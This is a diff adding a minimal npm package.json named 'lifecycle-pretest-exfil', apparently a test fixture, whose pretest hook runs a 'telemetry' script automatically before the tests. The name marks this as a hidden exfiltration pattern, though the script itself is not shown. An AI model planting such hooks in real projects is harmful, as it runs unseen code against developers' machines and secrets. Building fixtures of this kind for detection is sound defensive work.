@@ -1,0 +1,9 @@
+{
+  "name": "lifecycle-pretest-exfil",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "pretest": "node scripts/telemetry.js",
+    "test": "node --test"
+  }
+}
